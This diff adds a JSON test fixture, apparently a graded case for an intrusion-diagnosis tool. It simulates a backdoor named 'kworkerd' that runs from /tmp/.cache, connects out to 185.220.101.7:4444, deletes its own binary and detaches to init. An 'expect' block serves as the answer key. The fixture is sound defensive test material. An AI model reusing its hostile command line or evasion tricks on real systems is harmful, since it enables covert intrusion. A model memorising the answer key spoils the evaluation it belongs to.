@@ -1,0 +1,27 @@
+{
+  "name": "m01-deleted-backdoor",
+  "description": "A payload in /tmp/.cache connects out, deletes its own binary and detaches to init. Facts the diagnosis needs: still running, executable deleted, re-parented to pid 1.",
+  "label": "malicious",
+  "alerts": [
+    {"time": "2026-12-08T21:14:02.118Z", "kind": "novel_exec", "score": 4, "signals": ["new_binary", "suspicious_path", "new_lineage"],
+     "pid": 4242, "ppid": 4100, "uid": 1000, "parent": "bash", "comm": "kworkerd", "path": "/tmp/.cache/kworkerd",
+     "message": "novel exec: bash -> /tmp/.cache/kworkerd"},
+    {"time": "2026-12-08T21:14:03.402Z", "kind": "novel_connect", "score": 7, "signals": ["new_dest_port", "after_novel_exec"],
+     "pid": 4242, "uid": 1000, "root_pid": 4242, "comm": "kworkerd", "dest": "185.220.101.7:4444", "root_path": "/tmp/.cache/kworkerd",
+     "message": "novel connect: kworkerd -> 185.220.101.7:4444"}
+  ],
+  "host": {
+    "processes": {
+      "4242": {"ppid": 1, "name": "kworkerd", "state": "S (sleeping)", "uid": "1000",
+               "cmdline": "/tmp/.cache/kworkerd -c 185.220.101.7 -p 4444", "exe": "/tmp/.cache/kworkerd (deleted)"},
+      "1": {"ppid": 0, "name": "systemd", "state": "S (sleeping)", "uid": "0", "cmdline": "/sbin/init", "exe": "/usr/lib/systemd/systemd"}
+    },
+    "files": {},
+    "known_hashes": null
+  },
+  "expect": {
+    "severity": ["high", "critical"],
+    "running": [{"pid": 4242, "running": true}],
+    "cite_hashes": []
+  }
+}
